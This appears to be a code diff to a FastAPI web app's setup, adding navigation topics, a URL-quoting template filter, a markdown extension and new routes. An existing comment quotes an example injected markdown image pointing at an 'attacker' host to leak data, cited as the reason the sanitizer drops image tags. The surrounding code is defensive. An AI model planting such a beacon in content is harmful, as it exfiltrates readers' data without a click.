@@ -6,6 +6,7 @@ import threading
 import webbrowser
 from pathlib import Path
 from typing import Protocol, cast
+from urllib.parse import quote
 
 import uvicorn
 from fastapi import FastAPI, Request
@@ -34,9 +35,17 @@ def create_app(config: DistillConfig) -> FastAPI:
 
     def theme_context(_request: Request) -> dict[str, object]:
         collection = load_themes()
+        nav_topics: list[str] = []
+        try:
+            from distill.library import Library
+
+            nav_topics = Library(config).get_topics()[:12]
+        except Exception:
+            nav_topics = []
         return {
             "theme_collection": collection.to_row(),
             "theme_controls": appearance_controls(collection, token=app.state.theme_token),
+            "nav_topics": nav_topics,
         }
 
     templates = Jinja2Templates(directory=WEB_DIR / "templates", context_processors=[theme_context])
@@ -60,7 +69,7 @@ def create_app(config: DistillConfig) -> FastAPI:
         import nh3
 
         def md_filter(text: str) -> str:
-            html = md_lib.markdown(text, extensions=["tables", "fenced_code"])
+            html = md_lib.markdown(text, extensions=["tables", "fenced_code", "sane_lists"])
             # Drop <img>: an injected `![](http://attacker/leak?d=...)` in
             # ingested content would otherwise survive nh3 and auto-load on page
             # view -- a zero-click exfiltration beacon. Also restrict link
@@ -83,11 +92,16 @@ def create_app(config: DistillConfig) -> FastAPI:
     jinja_env = cast(_JinjaEnv, templates.env)
     filters = jinja_env.filters
     globals_map = jinja_env.globals
+
+    def _urlseg_filter(value: object) -> str:
+        return quote(str(value), safe="")
+
     filters["markdown"] = md_filter
     filters["format_date"] = format_date
     filters["duration"] = duration_str
     filters["format_timestamp"] = format_run_timestamp
     filters["strip_frontmatter"] = strip_frontmatter
+    filters["urlseg"] = _urlseg_filter
     globals_map["asset_version"] = str((WEB_DIR / "static" / "style.css").stat().st_mtime_ns)
     globals_map["script_version"] = str((WEB_DIR / "static" / "app.js").stat().st_mtime_ns)
 
@@ -112,12 +126,25 @@ def create_app(config: DistillConfig) -> FastAPI:
         response.headers["Referrer-Policy"] = "no-referrer"
         return response
 
-    from distill.web.routes import channels, costs, dashboard, topics, videos, watchlist
+    from distill.web.routes import (
+        channels,
+        costs,
+        dashboard,
+        papers,
+        search,
+        sites,
+        topics,
+        videos,
+        watchlist,
+    )
 
     app.include_router(dashboard.router)
     app.include_router(topics.router)
     app.include_router(channels.router)
     app.include_router(videos.router)
+    app.include_router(papers.router)
+    app.include_router(sites.router)
+    app.include_router(search.router)
     app.include_router(costs.router)
     app.include_router(watchlist.router)
     from distill.web.theme_routes import router as theme_router
